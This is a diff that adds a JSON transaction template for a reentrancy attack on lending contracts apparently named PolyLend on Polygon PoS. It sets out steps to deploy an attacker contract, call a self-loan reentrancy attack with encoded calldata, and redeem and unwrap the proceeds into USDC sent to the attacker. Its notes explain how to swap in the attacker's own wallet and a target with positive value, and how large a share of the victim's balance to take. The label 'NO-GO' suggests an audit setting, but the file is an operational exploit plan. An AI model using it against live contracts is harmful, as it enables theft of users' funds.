@@ -1,0 +1,32 @@
+{
+ "chain_id": 137,
+ "network": "Polygon PoS",
+ "pinned_block": 99934018,
+ "note": "EX-386 NO-GO templates. Current v2-v5 CTF collateral pays 0; winning 10 WCOL frozen in v1. Sample deploy uses owner placeholder 0x...dEaD and target v4/9912 (zero value); replace owner with your EOA and target with a pool/position/condition that has positive value before broadcast. Use run.sh --broadcast for guarded deploy+attack+redeem.",
+ "transactions": [
+  {
+   "step": "deploy_PolyLendAttacker",
+   "from": "<ATTACKER_EOA>",
+   "to": "",
+   "value_hex": "0x0",
+   "data": "",
+   "note": "creation bytecode + abi-encoded constructor(owner=0x...dEaD placeholder, pool=v4, positionId=9912, conditionId=9912); replace owner/args for your key/positive-value target"
+  },
+  {
+   "step": "attack_self_loan_reentrancy",
+   "from": "<ATTACKER_EOA>",
+   "to": "<DEPLOYED_ATTACKER_CONTRACT>",
+   "value_hex": "0x0",
+   "data": "0x52350d8b00000000000000000000000000000000000000000000000000000000000f42400000000000000000000000000000000000000000000000000000000000000001",
+   "note": "attack(collateralUnits=1000000, reenter=true); call from owner; choose c ~ victim balance/10"
+  },
+  {
+   "step": "redeem_and_unwrap",
+   "from": "<ATTACKER_EOA>",
+   "to": "<DEPLOYED_ATTACKER_CONTRACT>",
+   "value_hex": "0x0",
+   "data": "0x5a1abe61",
+   "note": "redeemPositions(WCOL,0,condition,[1,2]) + WCOL.unwrap + transfer USDC to owner"
+  }
+ ]
+}
